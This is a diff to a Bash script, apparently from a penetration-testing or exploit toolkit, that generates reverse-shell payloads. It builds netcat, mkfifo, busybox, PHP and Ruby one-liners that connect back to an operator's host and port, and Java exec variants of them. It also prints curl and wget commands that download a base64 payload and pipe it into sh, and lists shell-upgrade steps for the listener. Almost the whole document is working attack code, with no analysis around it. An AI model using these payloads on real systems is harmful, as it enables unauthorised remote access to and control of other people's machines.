@@ -15,7 +15,7 @@ prepare_generic_linux_shell() {
         host_ip=$(get_host_ip)  # Function to get the host IP address
     fi
     if [[ -z $default_shell ]]; then
-        default_shell="/bin/sh"
+        default_shell="/bin/bash"
     fi   
 }
 
@@ -82,7 +82,7 @@ get_python_reverse_shell() {
 
 get_nc_reverse_shell_simple() {
     prepare_generic_linux_shell
-    local reverse_shell='nc '"$host_ip"' '"$host_port"' -e '"$default_shell"
+    local reverse_shell="nc $host_ip $host_port -e \"$default_shell\""
     if [[ ! -z "$reverse_type" ]] && [[ $reverse_type == "java_exec" ]]; then
         reverse_shell="{\"nc\", \"$host_ip\" , \"$host_port\", \"-e\", \"$default_shell\"}"
     fi
@@ -91,29 +91,29 @@ get_nc_reverse_shell_simple() {
 
 get_nc_reverse_shell() {
     prepare_generic_linux_shell
-    local reverse_shell='rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc '"$host_ip"' '"$host_port"' >/tmp/f'
+    local reverse_shell="rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|$default_shell -i 2>&1|nc $host_ip $host_port >/tmp/f"
     if [[ ! -z "$reverse_type" ]] && [[ $reverse_type == "java_exec" ]]; then
         reverse_shell=$(echo $reverse_shell | sed 's/"/\\"/g')
-        reverse_shell="{\"bash\", \"-c\" , \"$reverse_shell\"}"
+        reverse_shell="{\"$default_shell\", \"-c\" , \"$reverse_shell\"}"
     fi
     echo "$reverse_shell"
 }
 
 get_busybox_reverse_shell() {
     prepare_generic_linux_shell
-    local reverse_shell='busybox nc '"$host_ip"' '"$host_port"' -e /bin/sh'
+    local reverse_shell="busybox nc \"$host_ip\" \"$host_port\" -e \"$default_shell\""
     if [[ -z "$no_hup" ]] || [[ "$no_hup" == "true" ]]; then
         reverse_shell='nohup '"$reverse_shell"' &'
     fi
     if [[ ! -z "$reverse_type" ]] && [[ $reverse_type == "java_exec" ]]; then
-        reverse_shell="{\"busybox\", \"nc\" , \"$host_ip\", \"$host_port\", \"-e\", \"/bin/sh\"}"
+        reverse_shell="{\"busybox\", \"nc\" , \"$host_ip\", \"$host_port\", \"-e\", \"$default_shell\"}"
     fi
     echo "$reverse_shell"
 }
 
 get_php_reverse_shell() {
     prepare_generic_linux_shell
-    local reverse_shell="\$sock=fsockopen(\"$host_ip\",$host_port);\$proc=proc_open(\"/bin/sh -i\", array(0=>\$sock, 1=>\$sock, 2=>\$sock),\$pipes);"
+    local reverse_shell="\$sock=fsockopen(\"$host_ip\",$host_port);\$proc=proc_open(\"$default_shell -i\", array(0=>\$sock, 1=>\$sock, 2=>\$sock),\$pipes);"
     #local reverse_shell="\$sock=fsockopen(\"$host_ip\",$host_port);exec(\"/bin/sh -i <&3 >&3 2>&3\");"
     if [[ ! -z "$reverse_type" ]] && [[ $reverse_type == "java_exec" ]]; then
         reverse_shell=$(echo $reverse_shell | sed 's/"/\\"/g')
@@ -147,7 +147,7 @@ get_ruby_reverse_shell() {
     else
         dup2="33"
     fi
-    local reverse_shell="require 'socket'; s=TCPSocket.open(\"$host_ip\",$host_port); [0,1,2].each{|fd| syscall($dup2,s.fileno,fd)}; exec(\"/bin/sh -i\")"
+    local reverse_shell="require 'socket'; s=TCPSocket.open(\"$host_ip\",$host_port); [0,1,2].each{|fd| syscall($dup2,s.fileno,fd)}; exec(\"$default_shell -i\")"
     if [[ ! -z $reverse_type ]] && [[ $reverse_type == "java_exec" ]]; then
         reverse_shell=$(echo $reverse_shell | sed 's/"/\\"/g')
         reverse_shell="{\"ruby\", \"-e\" , \"$reverse_shell\"}"
@@ -398,18 +398,24 @@ get_twostage_reverse_shell() {
     shell_name+=".b64"
     echo '#!/bin/bash' > reverse_shell.sh
     echo "$cmd" >> reverse_shell.sh
-    base64 -w0 reverse_shell.sh > "$shell_name"
-    if [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == "wget" ]]; then
-        echo "wget -qO- http://$http_ip:$http_port/$exploit_path$shell_name | base64 -d | sh"
+    local base64_option=" | base64 -d | sh"
+    if [[ -z $two_stage_option ]] || [[ "$two_stage_option" != *"no_base64"* ]]; then
+        base64 -w0 reverse_shell.sh > "$shell_name"
+    else
+        cp reverse_shell.sh "$shell_name"
+        base64_option=" | sh"
+    fi
+    if [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"wget"* ]]; then
+        echo "wget -qO- http://$http_ip:$http_port/$exploit_path$shell_name $base64_option"
         return 0
-    elif [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == "wget_runscript" ]]; then
+    elif [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"wget_runscript"* ]]; then
         echo "wget http://$http_ip:$http_port/$exploit_path$shell_name -O /tmp/$shell_name"
         echo "base64 -d /tmp/$shell_name > /tmp/$shell_name.sh"
         echo "chmod +x /tmp/$shell_name.sh"
         echo "/tmp/$shell_name.sh"
         return 0    
     else
-        echo "curl http://$http_ip:$http_port/$exploit_path$shell_name | base64 -d | sh"
+        echo "curl http://$http_ip:$http_port/$exploit_path$shell_name $base64_option"
     fi
     
 }
@@ -525,6 +531,7 @@ start_listener() {
     echo "Starting listener on port $host_port..."
     echo "/bin/sh -i"
     echo "/usr/bin/script -qc /bin/bash /dev/null"
+    echo "exec busybox ash -i"
     echo "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'"
     echo "python3 -c 'import pty; pty.spawn(\"/bin/sh\")'"
     echo "Ctrl-Z"
@@ -532,6 +539,7 @@ start_listener() {
     echo "stty raw -echo; fg"
     echo "export TERM=$terminal_type; export SHELL=bash; stty rows $stty_rows columns $stty_columns; reset"
     echo "export TERM=$terminal_type; export SHELL=sh; stty rows $stty_rows columns $stty_columns; reset"
+    echo "export TERM=$terminal_type; export SHELL=ash; stty rows $stty_rows columns $stty_columns; reset"
     netcat_options="-k -l -v -n -p $host_port"
     echo "Netcat options: $netcat_options"
     # for interactive
